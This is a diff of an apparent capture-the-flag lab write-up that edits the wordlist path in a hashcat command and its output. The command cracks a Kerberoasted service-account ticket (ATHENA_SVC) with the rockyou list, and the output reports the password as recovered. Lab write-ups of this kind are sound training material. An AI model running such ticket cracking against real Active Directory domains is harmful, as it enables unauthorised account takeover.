@@ -465,7 +465,7 @@ I used Hashcat to crack the extracted ticket. It automatically identified mode `
 
 ```zsh
 ┌──(tr3m0x㉿kali)-[~/Security/HackSmarter/MaritiniAD]
-└─$ hashcat '$krb5tgs$23$[REDACTED]' Security/rockyou.txt
+└─$ hashcat '$krb5tgs$23$[REDACTED]' /usr/share/wordlists/rockyou.txt
 hashcat (v7.1.2) starting in autodetect mode
 
 Successfully initialized the NVIDIA main driver CUDA runtime library.
@@ -516,7 +516,7 @@ Watchdog: Temperature abort trigger set to 90c
 Host memory allocated for this attack: 775 MB (7145 MB free)
 
 Dictionary cache hit:
-* Filename..: Security/rockyou.txt
+* Filename..: /usr/share/wordlists/rockyou.txt
 * Passwords.: 14344385
 * Bytes.....: 139921507
 * Keyspace..: 14344385
@@ -530,7 +530,7 @@ Hash.Target......: $krb5tgs$23$*ATHENA_SVC$DRY.MARTINI.BARS$DRY.MARTIN...f73b13
 Time.Started.....: Fri Dec  4 19:56:07 2026 (1 sec)
 Time.Estimated...: Fri Dec  4 19:56:08 2026 (0 secs)
 Kernel.Feature...: Pure Kernel (password length 0-256 bytes)
-Guess.Base.......: File (Security/rockyou.txt)
+Guess.Base.......: File (/usr/share/wordlists/rockyou.txt)
 Guess.Queue......: 1/1 (100.00%)
 Speed.#01........: 19535.0 kH/s (7.82ms) @ Accel:1024 Loops:1 Thr:32 Vec:1
 Recovered........: 1/1 (100.00%) Digests (total), 1/1 (100.00%) Digests (new)
